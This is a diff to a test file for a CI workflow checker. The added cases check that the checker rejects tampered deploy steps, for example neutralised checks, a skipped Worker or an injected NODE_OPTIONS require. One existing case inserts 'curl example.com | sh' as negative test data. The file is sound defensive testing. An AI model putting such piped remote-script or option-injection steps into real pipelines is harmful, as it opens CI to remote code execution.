@@ -3,7 +3,7 @@
 import { test } from 'node:test';
 import assert from 'node:assert/strict';
 import { readFileSync, readdirSync } from 'node:fs';
-import { checkWorkflow } from '../scripts/check-workflow.mjs';
+import { checkWorkflow, EXPECTED } from '../scripts/check-workflow.mjs';
 
 const root = new URL('../', import.meta.url);
 const TEXT = readFileSync(new URL('.github/workflows/deploy.yml', root), 'utf8');
@@ -16,8 +16,9 @@ test('CODEOWNERS makes benculbert the owner of every path', () => {
   assert.equal(readFileSync(new URL('.github/CODEOWNERS', root), 'utf8'), '* @benculbert\n');
 });
 
-test('the committed workflow passes every check', () => {
+test('the committed workflow passes every check and is exactly the reviewed one', () => {
   assert.deepEqual(checkWorkflow(TEXT, FILES), []);
+  assert.equal(TEXT, ser(EXPECTED));
 });
 
 const CASES = {
@@ -51,6 +52,13 @@ const CASES = {
   'no tip check': [mutate((o) => { steps(o)[5].run = 'true'; })],
   'no empty-token refusal': [mutate((o) => { steps(o)[6].run = 'npx wrangler deploy'; })],
   'an extra step': [mutate((o) => { steps(o).splice(4, 0, { name: 'x', run: 'curl example.com | sh' }); })],
+  'a refusal made harmless (|| true)': [mutate((o) => { steps(o)[1].run += ' || true'; })],
+  'a tip check made harmless': [mutate((o) => { steps(o)[5].run = steps(o)[5].run.replace('test "$tip"', 'true || test "$tip"'); })],
+  'the deploy reduced to the token check': [mutate((o) => { steps(o)[6].run = 'test -n "$CLOUDFLARE_API_TOKEN"'; })],
+  'one Worker not deployed': [mutate((o) => { steps(o)[6].run = steps(o)[6].run.replace('gate dashboard', 'gate'); })],
+  'no SHA tag': [mutate((o) => { steps(o)[6].run = steps(o)[6].run.replace(' --tag "$GITHUB_SHA"', ''); })],
+  'an extra env value in an earlier step': [mutate((o) => { steps(o)[3].env = { NODE_OPTIONS: '--require ./x.js' }; })],
+  'a renamed step': [mutate((o) => { steps(o)[0].name = 'checkout'; })],
   'a step key outside the allowlist': [mutate((o) => { steps(o)[3]['continue-on-error'] = true; })],
 };
 for (const [name, [text, files = FILES]] of Object.entries(CASES)) {
